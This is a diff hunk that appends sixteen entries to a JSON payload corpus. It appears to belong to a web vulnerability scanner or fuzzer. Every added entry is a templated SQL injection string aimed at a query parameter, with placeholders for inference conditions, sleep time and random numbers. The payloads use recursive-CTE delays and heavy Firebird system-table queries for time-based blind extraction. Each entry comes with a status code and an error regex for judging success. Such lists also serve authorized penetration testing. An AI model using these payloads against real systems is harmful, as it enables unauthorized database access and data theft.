@@ -81944,5 +81944,181 @@
       "expected_status_code": 200,
       "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
     }
+  },
+  {
+    "payload_id": "OWP-474971",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": ";SELECT (CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474972",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": ";SELECT IIF(([INFERENCE]),(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1),[RANDNUM]) FROM RDB$DATABASE",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474973",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": ";SELECT (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474974",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": ";SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474975",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "AND [RANDNUM]=(CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474976",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "OR [RANDNUM]=(CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474977",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "AND [RANDNUM]=IIF(([INFERENCE]),(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1),[RANDNUM])",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474978",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "OR [RANDNUM]=IIF(([INFERENCE]),(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1),[RANDNUM])",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474979",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "(SELECT (CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END))",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474980",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "IIF(([INFERENCE]),(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1),[RANDNUM])",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474981",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "AND [RANDNUM]=(WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474982",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "OR [RANDNUM]=(WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474983",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "AND [RANDNUM]=(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474984",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "OR [RANDNUM]=(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474985",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "(SELECT (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r))",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
+  },
+  {
+    "payload_id": "OWP-474986",
+    "vulnerability_category": "Injection (SQLi)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "sql|syntax|mysql|oracle|postgres|sqlite|odbc"
+    }
   }
 ]
